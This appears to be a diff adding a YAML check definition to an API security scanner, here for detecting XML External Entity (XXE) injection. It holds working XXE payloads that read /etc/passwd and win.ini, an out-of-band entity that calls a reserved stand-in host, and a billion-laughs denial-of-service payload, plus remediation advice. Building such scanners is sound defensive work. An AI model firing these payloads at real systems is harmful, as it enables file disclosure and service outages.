@@ -1,0 +1,82 @@
+schema_version: 2
+id: xxe
+name: XML External Entity Injection
+category: injection
+check: xxe
+severity: high
+confidence: certain
+description: >-
+  Detects XML External Entity (XXE) injection on endpoints that accept XML. The
+  xxe check only runs against XML content types; it declares an external entity
+  pointing at a well-known local file and confirms the finding when a signature
+  of that file's contents appears in the response and not in the baseline. An
+  XML parser error signature absent from the baseline is reported tentatively.
+  Out-of-band variants reference only reserved example hosts.
+cwe:
+  - CWE-611
+owasp:
+  - "API8:2023 Security Misconfiguration"
+  - "A05:2021 Security Misconfiguration"
+targets:
+  locations: [body]
+  content_types:
+    - application/xml
+    - text/xml
+    - application/soap+xml
+    - image/svg+xml
+# In-band file-read payloads come first (highest signal, non-destructive). The
+# billion-laughs entity-expansion payload is denial of service and is marked
+# destructive so it only runs with --allow-destructive. The OOB payload targets
+# the reserved .invalid TLD, never a real third-party host.
+payloads:
+  - value: |
+      <?xml version="1.0"?>
+      <!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+      <foo>&xxe;</foo>
+    description: In-band file disclosure of /etc/passwd (Unix).
+  - value: |
+      <?xml version="1.0"?>
+      <!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/hostname">]>
+      <foo>&xxe;</foo>
+    description: In-band file disclosure of /etc/hostname (Unix).
+  - value: |
+      <?xml version="1.0"?>
+      <!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///c:/windows/win.ini">]>
+      <foo>&xxe;</foo>
+    description: In-band file disclosure of win.ini (Windows).
+  - value: |
+      <foo xmlns:xi="http://www.w3.org/2001/XInclude">
+        <xi:include parse="text" href="file:///etc/passwd"/>
+      </foo>
+    description: XInclude-based file disclosure (no DOCTYPE required).
+  - value: |
+      <?xml version="1.0"?>
+      <!DOCTYPE foo [
+        <!ENTITY % remote SYSTEM "https://ck-oob.invalid/x.dtd">
+        %remote;
+      ]>
+      <foo>test</foo>
+    description: >-
+      Out-of-band parameter entity (reserved .invalid host only). Requires an
+      out-of-band collaborator; inert unless one is configured.
+  - value: |
+      <?xml version="1.0"?>
+      <!DOCTYPE lolz [
+        <!ENTITY lol "lol">
+        <!ENTITY lol2 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;">
+        <!ENTITY lol3 "&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;">
+      ]>
+      <lolz>&lol3;</lolz>
+    destructive: true
+    description: Billion-laughs entity expansion (denial of service).
+remediation: >-
+  Disable DOCTYPE and external-entity processing in the XML parser. Use a
+  hardened or safe-by-default parser (for example defusedxml in Python, or set
+  disallow-doctype-decl and disable external general/parameter entities in
+  Java), do not allow the parser to perform network access, and reject requests
+  whose XML contains a DOCTYPE declaration.
+references:
+  - "https://cheatsheetseries.owasp.org/cheatsheets/XML_External_Entity_Prevention_Cheat_Sheet.html"
+  - "https://portswigger.net/web-security/xxe"
+  - "https://owasp.org/API-Security/editions/2023/en/0xa8-security-misconfiguration/"
+tags: [injection, xxe, xml, owasp-api8]
